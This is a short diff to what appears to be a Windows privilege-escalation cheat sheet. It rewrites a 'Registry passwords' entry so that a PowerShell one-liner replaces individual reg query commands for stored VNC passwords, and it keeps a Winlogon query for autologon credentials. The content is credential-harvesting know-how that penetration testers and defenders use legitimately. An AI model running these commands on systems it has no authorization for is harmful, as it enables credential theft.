@@ -687,12 +687,8 @@ more < normalfile.txt:hiddenstream.txt`,
             {
                 title: "Registry passwords",
                 description: "Credentials in the registry: VNC, autologon, SNMP, PuTTY, 'password'.",
-                code: `# 1. Read the weakly encrypted VNC password - decrypt it offline (https://github.com/frizb/PasswordDecrypts)
-reg query "HKCU\\Software\\ORL\\WinVNC3\\Password"
-reg query "HKEY_LOCAL_USER\\Software\\TigerVNC\\WinVNC4"
-reg query "HKEY_LOCAL_MACHINE\\SOFTWARE\\RealVNC\\vncserver"
-reg query "HKEY_CURRENT_USER\\Software\\TightVNC\\Server"
-reg query "HKLM\\SOFTWARE\\TightVNC\\Server\\ControlPassword"
+                code: `# 1. Read vnc entries in the registry (matches all with vnc) - https://github.com/frizb/PasswordDecrypts
+@('HKLM\\SOFTWARE','HKCU\\SOFTWARE') | %{ reg query $_ /f VNC /s /k 2>$null } | ?{ $_ -match '^HKEY' } | %{ reg query $_ /s }
  
 # 2. Read the Winlogon key - look for DefaultUserName/DefaultPassword (autologon)
 reg query "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\Currentversion\\Winlogon"
